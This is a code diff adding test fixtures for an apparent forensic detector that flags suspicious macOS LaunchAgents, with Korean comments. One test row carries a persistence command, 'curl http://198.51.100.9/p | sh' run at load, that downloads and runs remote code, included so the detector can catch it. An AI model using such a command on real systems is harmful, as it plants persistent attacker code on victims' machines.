@@ -252,6 +252,24 @@ def systemd_unit(exec_start: str, *, user: str = "root", unit_dir: str = "/etc/s
     }
 
 
+def launch_agent(label: str, program: str, *args: str, owner: str = "alice") -> dict[str, object]:
+    """LaunchAgent 플리스트 한 개(macos.py:513-521). 이 계열에는 수집기 위험 표시가 없다."""
+    return {
+        "kind": "macos-system",
+        "row": {
+            "artifact_type": "macos-launch-agent",
+            "path": f"/Users/{owner}/Library/LaunchAgents/{label}.plist",
+            "details": {
+                "label": label,
+                "program": program,
+                "program_arguments": list(args),
+                "run_at_load": True,
+                "owner": owner,
+            },
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -562,6 +580,26 @@ CASES = {
                 cron("/usr/local/bin/backup.sh", run_as="root"),
                 systemd_unit("/usr/sbin/sshd -D"),
                 systemd_unit("/usr/bin/myapp", unit_dir="/etc/systemd/system"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.launch_agent_runs_something_changeable": {
+        # 바꿔 쓸 수 있는 자리의 파일이거나, 셸로 내려받아 실행하는 형태.
+        "positive": {
+            "rows": [
+                launch_agent("com.example.updater", "/tmp/updater"),
+                launch_agent("com.example.helper", "/bin/sh", "-c", "curl http://198.51.100.9/p | sh"),
+                launch_agent("com.example.share", "/Users/Shared/agent"),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # 정식 설치 경로에서 도는 것들. 홈의 Library 안은 LaunchAgent 의 정상 자리다.
+        "negative": {
+            "rows": [
+                launch_agent("com.apple.safari.helper", "/Applications/Safari.app/Contents/MacOS/helper"),
+                launch_agent("com.example.app", "/usr/local/bin/myapp", "--daemon"),
+                launch_agent("com.example.home", "/Users/alice/Library/Application Support/App/run"),
             ],
             "flagged": [],
         },
